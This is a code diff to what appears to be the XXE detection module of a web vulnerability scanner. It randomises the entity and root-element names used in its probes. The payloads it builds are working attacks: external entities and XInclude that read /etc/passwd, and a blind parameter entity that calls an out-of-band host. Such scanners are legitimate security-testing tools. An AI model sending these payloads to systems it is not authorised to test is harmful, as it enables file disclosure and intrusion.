@@ -12,7 +12,8 @@ fn remediation() {
 }
 
 fn xinclude() {
-    "<kgi xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include parse=\"text\" href=\"file:///etc/passwd\"/></kgi>"
+    let root = "r" + kg_token();
+    "<" + root + " xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include parse=\"text\" href=\"file:///etc/passwd\"/></" + root + ">"
 }
 
 // XML element text points of the body (no attributes, no nested values).
@@ -40,7 +41,8 @@ fn with_dtd(body, dtd) {
 
 // The blind parameter-entity document for root element `name`.
 fn blind_doc(name) {
-    "<?xml version=\"1.0\"?><!DOCTYPE " + name + " [<!ENTITY % kgo SYSTEM \"http://{{oast:xxe-oob}}/x\"> %kgo;]><" + name + "/>"
+    let pe = "p" + kg_token();
+    "<?xml version=\"1.0\"?><!DOCTYPE " + name + " [<!ENTITY % " + pe + " SYSTEM \"http://{{oast:xxe-oob}}/x\"> %" + pe + ";]><" + name + "/>"
 }
 
 // XInclude of /etc/passwd written into `points`; the first hit as an issue list.
@@ -69,7 +71,8 @@ fn check(ex) {
     let body = req.body;
     let trimmed = body;
     trimmed.trim();
-    let ent = "<!ENTITY kgx SYSTEM \"file:///etc/passwd\">";
+    let en = "e" + kg_token();
+    let ent = "<!ENTITY " + en + " SYSTEM \"file:///etc/passwd\">";
 
     // A JSON endpoint that also accepts XML.
     if ct.contains("json") && trimmed.starts_with("{") {
@@ -83,11 +86,11 @@ fn check(ex) {
         if type_of(d) == "map" {
             for k in d.keys() {
                 if regex_is_match("^[A-Za-z_][A-Za-z0-9_.-]{0,40}$", k) {
-                    inner += "<" + k + ">&kgx;</" + k + ">";
+                    inner += "<" + k + ">&" + en + ";</" + k + ">";
                 }
             }
         }
-        if inner == "" { inner = "&kgx;"; }
+        if inner == "" { inner = "&" + en + ";"; }
         let doc = "<?xml version=\"1.0\"?><!DOCTYPE root [" + ent + "]><root>" + inner + "</root>";
         let r = scan.probe(ex.id, "", "", #{body: doc, content_type: "application/xml"});
         let m = regex_find(file_re(), r.body);
@@ -124,7 +127,7 @@ fn check(ex) {
     let send_ct = if ct == "" { "application/xml" } else { ct };
 
     // The whole document replaced.
-    let whole = "<?xml version=\"1.0\"?><!DOCTYPE " + name + " [" + ent + "]><" + name + ">&kgx;</" + name + ">";
+    let whole = "<?xml version=\"1.0\"?><!DOCTYPE " + name + " [" + ent + "]><" + name + ">&" + en + ";</" + name + ">";
     let r = scan.probe(ex.id, "", "", #{body: whole, content_type: send_ct});
     let m = regex_find(file_re(), r.body);
     if m != () {
@@ -140,7 +143,7 @@ fn check(ex) {
     if !has_dtd {
         let doc = with_dtd(body, "<!DOCTYPE " + name + " [" + ent + "]>");
         for p in texts {
-            let r = scan.probe(ex.id, p.id, "&kgx;", #{raw: true, body: doc});
+            let r = scan.probe(ex.id, p.id, "&" + en + ";", #{raw: true, body: doc});
             let m = regex_find(file_re(), r.body);
             if m != () {
                 return [kg_issue("xxe", "XML external entity injection", "high", "certain", p, r,
